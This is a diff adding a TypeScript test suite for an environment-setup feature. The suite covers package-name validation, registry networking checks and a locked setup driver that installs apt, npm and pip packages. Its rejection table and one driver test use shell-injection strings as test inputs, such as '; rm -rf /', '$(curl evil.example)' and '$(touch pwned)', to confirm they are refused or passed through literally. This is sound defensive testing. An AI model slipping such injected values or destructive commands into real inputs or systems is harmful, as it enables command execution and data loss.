@@ -1,0 +1,476 @@
+import { spawnSync } from "node:child_process"
+import {
+	chmodSync,
+	existsSync,
+	mkdtempSync,
+	readFileSync,
+	realpathSync,
+	rmSync,
+	writeFileSync,
+} from "node:fs"
+import { tmpdir } from "node:os"
+import { join } from "node:path"
+import { EnvironmentConfig } from "@checkfu/sdk/Schemas"
+import * as Effect from "effect/Effect"
+import * as Schema from "effect/Schema"
+import { afterEach, describe, expect, it } from "vitest"
+import type { ExecOptions, ExecResult, Sandbox } from "../src/Sandbox/Sandboxes.ts"
+import { SandboxError, TIMED_OUT } from "../src/Sandbox/Sandboxes.ts"
+import { PACKAGE_REGISTRY_HOSTS, SETUP_REGISTRY_HOSTS } from "../src/Workspace/MachineEgress.ts"
+import {
+	SETUP_DRIVER,
+	SETUP_LOCK,
+	SETUP_STATE,
+	readSetupResult,
+	runSetup,
+	setupCommand,
+	setupNetworkingProblem,
+	setupNotice,
+} from "../src/Workspace/MachineSetup.ts"
+
+const decodeConfig = Schema.decodeUnknownResult(EnvironmentConfig)
+
+const configWith = (setup: unknown) => ({
+	type: "cloud",
+	networking: { type: "unrestricted" },
+	setup,
+})
+
+describe("environment setup contract", () => {
+	it("accepts registry names, exact versions and a script", () => {
+		expect(
+			decodeConfig(
+				configWith({
+					packages: {
+						apt: ["ripgrep", "libssl-dev", "g++", "libstdc++6"],
+						npm: ["@scope/cli@1.2.3", "typescript", "vercel@39.1.0-beta.2"],
+						pip: ["httpie==3.2.4", "requests[socks]", "black"],
+					},
+					script: "gh --version",
+				}),
+			)._tag,
+		).toBe("Success")
+	})
+
+	it.each([
+		["apt", "; rm -rf /"],
+		["apt", "$(curl evil.example)"],
+		["apt", "-o"],
+		["apt", "ripgrep-"],
+		["apt", "-ripgrep"],
+		["npm", "cli && rm -rf /"],
+		["npm", "./local"],
+		["npm", "../package"],
+		["npm", "/abs/path"],
+		["npm", String.raw`dir\pkg`],
+		["npm", ".hidden"],
+		["npm", "pkg.tgz"],
+		["npm", "pkg.tar.gz"],
+		["npm", "pkg@^1.0.0"],
+		["npm", "pkg@~1.0.0"],
+		["npm", "pkg@*"],
+		["npm", "pkg@1.x"],
+		["npm", "pkg@>=1 <2"],
+		["npm", "-g"],
+		["pip", "requests; rm -rf /"],
+		["pip", "-e"],
+		["pip", "./local"],
+		["pip", "dir/pkg"],
+		["pip", "pkg.whl"],
+		["pip", "pkg.zip"],
+		["pip", "pkg.tar.bz2"],
+		["pip", "pkg.tbz"],
+		["pip", "pkg.tbz2"],
+		["pip", "pkg.tar.xz"],
+		["pip", "pkg.txz"],
+		["pip", "pkg.tgz"],
+		["pip", "pkg.egg"],
+		["npm", "pkg.egg"],
+		["pip", "requests>=2"],
+		["pip", "requests~=2.0"],
+		["pip", "$(whoami)"],
+	])("refuses the %s package %s", (manager, name) => {
+		expect(decodeConfig(configWith({ packages: { [manager]: [name] } }))._tag).toBe("Failure")
+	})
+
+	it("refuses more than 64 packages for one manager and a script over 16 KiB", () => {
+		const many = Array.from({ length: 65 }, (_, index) => `pkg${index}`)
+		expect(decodeConfig(configWith({ packages: { npm: many } }))._tag).toBe("Failure")
+		expect(decodeConfig(configWith({ script: "x".repeat(16_385) }))._tag).toBe("Failure")
+	})
+})
+
+describe("networking for setup", () => {
+	const limited = (allow_package_managers: boolean, allowed_hosts: ReadonlyArray<string> = []) => ({
+		type: "cloud" as const,
+		networking: {
+			type: "limited" as const,
+			allow_mcp_servers: false,
+			allow_package_managers,
+			allowed_hosts,
+		},
+		setup: { packages: { pip: ["httpie"], npm: ["typescript"] } },
+	})
+
+	it("takes each manager's hosts from the package registry list", () => {
+		for (const hosts of Object.values(SETUP_REGISTRY_HOSTS)) {
+			expect(hosts.length).toBeGreaterThan(0)
+			expect(hosts.every((host) => PACKAGE_REGISTRY_HOSTS.includes(host))).toBe(true)
+		}
+	})
+
+	it("refuses packages whose registries are reachable neither way, naming the missing hosts", () => {
+		expect(setupNetworkingProblem(limited(false))).toContain("pypi.org")
+		expect(setupNetworkingProblem(limited(false, ["registry.npmjs.org"]))).toContain(
+			"files.pythonhosted.org",
+		)
+		expect(setupNetworkingProblem(limited(false, ["registry.npmjs.org"]))).not.toContain(
+			"registry.npmjs.org",
+		)
+	})
+
+	it("accepts packages whose registries are allowed by host or by the package-manager switch", () => {
+		expect(setupNetworkingProblem(limited(true))).toBeUndefined()
+		expect(
+			setupNetworkingProblem(
+				limited(false, ["registry.npmjs.org", "PyPI.org", "files.pythonhosted.org"]),
+			),
+		).toBeUndefined()
+		expect(
+			setupNetworkingProblem({ ...limited(false), setup: { script: "echo only a script" } }),
+		).toBeUndefined()
+	})
+})
+
+describe("the setup command", () => {
+	it("runs all setup steps under one lock, with each name its own argument", () => {
+		expect(
+			setupCommand(
+				{ packages: { apt: ["ripgrep", "jq"], pip: ["httpie==3.2.4"] }, script: "echo" },
+				"/tmp/s.sh",
+			),
+		).toEqual([
+			"flock",
+			"-o",
+			SETUP_LOCK,
+			"bash",
+			"-c",
+			SETUP_DRIVER,
+			"bash",
+			SETUP_STATE,
+			"2",
+			"ripgrep",
+			"jq",
+			"0",
+			"1",
+			"httpie==3.2.4",
+			"/tmp/s.sh",
+		])
+	})
+
+	it("reads which step failed, and a run stopped at the limit", () => {
+		expect(
+			readSetupResult(
+				{
+					exitCode: 1,
+					stdout: "",
+					stderr: "checkfu-setup-step npm\nnpm ERR! 404\n\ncheckfu-setup-failed npm 1\n",
+				},
+				3,
+			),
+		).toEqual({ ok: false, step: "npm", tail: "npm ERR! 404" })
+		for (const exitCode of [TIMED_OUT, 137]) {
+			const outcome = readSetupResult(
+				{
+					exitCode,
+					stdout: "Collecting httpie",
+					stderr: "checkfu-setup-step apt\ncheckfu-setup-step pip\n",
+				},
+				600,
+			)
+			expect(outcome).toMatchObject({ ok: false, step: "pip" })
+			expect(outcome.ok === false && outcome.tail).toContain("stopped at its limit of 300 seconds")
+			expect(outcome.ok === false && outcome.tail).toContain("Collecting httpie")
+		}
+		expect(readSetupResult({ exitCode: 0, stdout: "", stderr: "" }, 7)).toEqual({
+			ok: true,
+			seconds: 7,
+		})
+		expect(setupNotice({ ok: false, step: "npm", tail: "x" })).toContain(
+			"failed at the npm packages",
+		)
+	})
+
+	it("says setup could not start when it failed before any step began", () => {
+		const outcome = readSetupResult(
+			{ exitCode: 1, stdout: "", stderr: "flock: cannot open lock file" },
+			0,
+		)
+		expect(outcome).toEqual({ ok: false, step: "start", tail: "flock: cannot open lock file" })
+		expect(setupNotice(outcome)).toContain("setup could not start")
+		expect(setupNotice(outcome)).not.toContain("apt")
+	})
+
+	it("starts the command from / with the remaining budget and a host timeout past the in-machine one", async () => {
+		const ran: Array<{ argv: ReadonlyArray<string>; options: ExecOptions | undefined }> = []
+		const written = new Map<string, string>()
+		const sandbox: Sandbox = {
+			incarnation: "inc-1",
+			exec: (command, options) =>
+				Effect.sync(() => {
+					ran.push({ argv: typeof command === "string" ? [command] : command, options })
+					return { exitCode: 0, stdout: "", stderr: "" } satisfies ExecResult
+				}),
+			readFile: () => Effect.succeed(new Uint8Array()),
+			readTextFile: () => Effect.succeed(""),
+			writeFile: (path, content) =>
+				Effect.sync(() => {
+					written.set(path, typeof content === "string" ? content : "")
+				}),
+		}
+		const outcome = await Effect.runPromise(
+			runSetup(
+				sandbox,
+				{ packages: { npm: ["typescript"] }, script: "cd /workspace/app" },
+				{ now: () => 0 },
+			),
+		)
+		expect(outcome).toEqual({ ok: true, seconds: 0 })
+		const [only, cleanup] = ran
+		const scriptPath = only?.argv.at(-1) ?? ""
+		expect(only?.argv.slice(4, 6)).toEqual(["/", "300"])
+		expect(only?.argv.slice(10, 14)).toEqual(["KILL", "flock", "-o", SETUP_LOCK])
+		expect(written.get(scriptPath)).toBe("cd /workspace/app")
+		expect(only?.options).toEqual({
+			env: { DEBIAN_FRONTEND: "noninteractive" },
+			timeout: 330_000,
+		})
+		expect(cleanup?.argv).toEqual(["rm", "-f", "--", scriptPath])
+	})
+})
+
+describe("a setup run with no outcome to keep", () => {
+	const sandboxWith = (overrides: Partial<Sandbox>): Sandbox => ({
+		incarnation: "inc-1",
+		exec: () => Effect.succeed({ exitCode: 0, stdout: "", stderr: "" } satisfies ExecResult),
+		readFile: () => Effect.succeed(new Uint8Array()),
+		readTextFile: () => Effect.succeed(""),
+		writeFile: () => Effect.void,
+		...overrides,
+	})
+	const runOnce = (sandbox: Sandbox) =>
+		Effect.runPromise(runSetup(sandbox, { script: "true" }, { now: () => 0 }))
+
+	it("keeps nothing when the script cannot be written, so the next command tries again", async () => {
+		expect(
+			await runOnce(
+				sandboxWith({
+					writeFile: () => Effect.fail(new SandboxError({ message: "storage hiccup" })),
+				}),
+			),
+		).toBeUndefined()
+	})
+
+	it("keeps nothing when the command cannot be sent", async () => {
+		expect(
+			await runOnce(
+				sandboxWith({
+					exec: (command) =>
+						Array.isArray(command) && command[0] === "rm"
+							? Effect.succeed({ exitCode: 0, stdout: "", stderr: "" })
+							: Effect.fail(new SandboxError({ message: "rpc dropped" })),
+				}),
+			),
+		).toBeUndefined()
+	})
+
+	it("keeps nothing when it timed out still waiting for an earlier run's lock", async () => {
+		expect(
+			await runOnce(
+				sandboxWith({
+					exec: (command) =>
+						Effect.succeed(
+							Array.isArray(command) && command[0] === "sh" && command.at(-1) === SETUP_STATE
+								? { exitCode: 0, stdout: "", stderr: "" }
+								: { exitCode: TIMED_OUT, stdout: "", stderr: "0 0" },
+						),
+				}),
+			),
+		).toBeUndefined()
+	})
+
+	it("still reports a timeout once a step had started", async () => {
+		const outcome = await runOnce(
+			sandboxWith({
+				exec: (command) =>
+					Effect.succeed(
+						Array.isArray(command) && command[0] === "sh" && command.at(-1) === SETUP_STATE
+							? { exitCode: 0, stdout: "checkfu-setup-step script\nstill building", stderr: "" }
+							: { exitCode: TIMED_OUT, stdout: "", stderr: "0 0" },
+					),
+			}),
+		)
+		expect(outcome).toMatchObject({ ok: false, step: "script" })
+	})
+})
+
+const onPath = (tool: string) => spawnSync("sh", ["-c", `command -v ${tool}`]).status === 0
+const hasWrapper = onPath("flock")
+
+describe("the setup driver, run by bash", () => {
+	let directory = ""
+	afterEach(() => {
+		if (directory !== "") {
+			const pids = join(directory, "pids")
+			if (existsSync(pids)) {
+				for (const pid of readFileSync(pids, "utf8")
+					.split(/\s+/u)
+					.filter((line) => /^\d+$/u.test(line))) {
+					spawnSync("kill", ["-KILL", pid], { stdio: "ignore", timeout: 5000 })
+				}
+			}
+			rmSync(directory, { recursive: true, force: true })
+		}
+	})
+
+	const stubbed = (failing?: string) => {
+		directory = realpathSync(mkdtempSync(join(tmpdir(), "checkfu-setup-")))
+		const log = join(directory, "log")
+		for (const name of ["apt-get", "dpkg", "npm", "python3"]) {
+			const path = join(directory, name)
+			writeFileSync(
+				path,
+				`#!/bin/sh\n{ printf '%s' "${name}"; for arg in "$@"; do printf '|%s' "$arg"; done; printf '\\n'; } >> "${log}"\n${failing === name ? 'echo "it broke" >&2; exit 3' : "exit 0"}\n`,
+			)
+			chmodSync(path, 0o755)
+		}
+		const command = (
+			setup: Parameters<typeof setupCommand>[0],
+			script: string | undefined,
+			options: { readonly state?: string } = {},
+		) => {
+			const scriptPath = join(directory, `setup-${Math.random().toString(36).slice(2)}.sh`)
+			if (script !== undefined) {
+				writeFileSync(scriptPath, script)
+			}
+			return setupCommand(
+				setup,
+				scriptPath,
+				options.state ?? join(directory, "state"),
+				join(directory, "lock"),
+			)
+		}
+		const exec = (argv: ReadonlyArray<string>) => {
+			const [program = "", ...rest] = argv
+			const started = Date.now()
+			const result = spawnSync(program, rest, {
+				cwd: directory,
+				env: { PATH: `${directory}:/usr/local/bin:/usr/bin:/bin`, LOG: log, DIR: directory },
+				encoding: "utf8",
+				stdio: ["ignore", "pipe", "pipe"],
+				timeout: 30_000,
+				killSignal: "SIGKILL",
+			})
+			return {
+				exitCode: result.status ?? (result.signal === "SIGKILL" ? 137 : -1),
+				stdout: result.stdout,
+				stderr: result.stderr,
+				ms: Date.now() - started,
+				calls: existsSync(log) ? readFileSync(log, "utf8").trimEnd().split("\n") : [],
+			}
+		}
+		const driverOnly = (argv: ReadonlyArray<string>) => argv.slice(argv.indexOf("bash"))
+		return { command, exec, driverOnly }
+	}
+
+	it("installs apt, then npm, then pip, then runs the script, passing each name literally", () => {
+		const { command, exec, driverOnly } = stubbed()
+		const odd = "$(touch pwned)"
+		const argv = command(
+			{
+				packages: {
+					pip: ["httpie==3.2.4"],
+					npm: ["@scope/cli@1.2.3", odd],
+					apt: ["ripgrep", "g++"],
+				},
+				script: "x",
+			},
+			'echo "script|$(pwd)" >> "$LOG"',
+		)
+		const result = exec(hasWrapper ? argv : driverOnly(argv))
+		expect(result.exitCode).toBe(0)
+		expect(result.calls).toEqual([
+			"dpkg|--configure|-a",
+			"apt-get|update|-qq",
+			"apt-get|install|-y|-qq|--no-install-recommends|--|ripgrep|g++",
+			`npm|install|-g|--no-fund|--no-audit|--|@scope/cli@1.2.3|${odd}`,
+			"python3|-P|-m|pip|install|--break-system-packages|--no-input|--disable-pip-version-check|--|httpie==3.2.4",
+			`script|${directory}`,
+		])
+		expect(existsSync(join(directory, "pwned"))).toBe(false)
+		expect(readSetupResult(result, 0)).toEqual({ ok: true, seconds: 0 })
+	})
+
+	it("stops at the first failing step and names it", () => {
+		const { command, exec, driverOnly } = stubbed("npm")
+		const argv = command(
+			{ packages: { npm: ["typescript"], pip: ["httpie"] }, script: "x" },
+			"echo never",
+		)
+		const result = exec(hasWrapper ? argv : driverOnly(argv))
+		expect(result.calls.map((call) => call.split("|")[0])).toEqual(["npm"])
+		expect(readSetupResult(result, 0)).toEqual({ ok: false, step: "npm", tail: "it broke" })
+	})
+
+	it("reports a failing script", () => {
+		const { command, exec, driverOnly } = stubbed()
+		const argv = command({ script: "x" }, 'echo "no such directory: /workspace/repo" >&2; exit 2')
+		const result = exec(hasWrapper ? argv : driverOnly(argv))
+		expect(readSetupResult(result, 0)).toEqual({
+			ok: false,
+			step: "script",
+			tail: "no such directory: /workspace/repo",
+		})
+	})
+
+	it("replays a finished run's outcome instead of installing again", () => {
+		const { command, exec, driverOnly } = stubbed("npm")
+		const setup = { packages: { npm: ["typescript"] } }
+		const first = exec(driverOnly(command(setup, undefined)))
+		const again = exec(driverOnly(command(setup, undefined)))
+		expect(first.calls).toEqual(again.calls)
+		expect(readSetupResult(again, 0)).toEqual(readSetupResult(first, 0))
+		expect(readSetupResult(again, 0)).toMatchObject({ ok: false, step: "npm" })
+	})
+
+	it("returns and retains a bounded tail even when a setup step emits a long line", () => {
+		const { command, exec, driverOnly } = stubbed()
+		const setup = () =>
+			exec(
+				driverOnly(command({ script: "x" }, String.raw`printf "%0100000d\n" 0; echo last; exit 2`)),
+			)
+		const first = setup()
+		const replay = setup()
+		expect(Buffer.byteLength(first.stdout)).toBeLessThan(8100)
+		expect(replay.stdout).toBe(first.stdout)
+		expect(readSetupResult(first, 0)).toMatchObject({ ok: false, step: "script" })
+		expect(readSetupResult(first, 0)).toEqual(readSetupResult(replay, 0))
+		expect(readFileSync(join(directory, "state", "output")).byteLength).toBeLessThanOrEqual(8000)
+	})
+
+	it.runIf(hasWrapper)(
+		"lets a later run take the lock while the script's background job is still running",
+		() => {
+			const { command, exec } = stubbed()
+			const first = exec(
+				command({ script: "x" }, 'sleep 30 >/dev/null 2>&1 & echo $! >> "$DIR/pids"', {
+					state: join(directory, "one"),
+				}),
+			)
+			expect(first.exitCode).toBe(0)
+			const second = exec(command({ script: "x" }, "true", { state: join(directory, "two") }))
+			expect(second.exitCode).toBe(0)
+			expect(second.ms).toBeLessThan(10_000)
+		},
+	)
+})
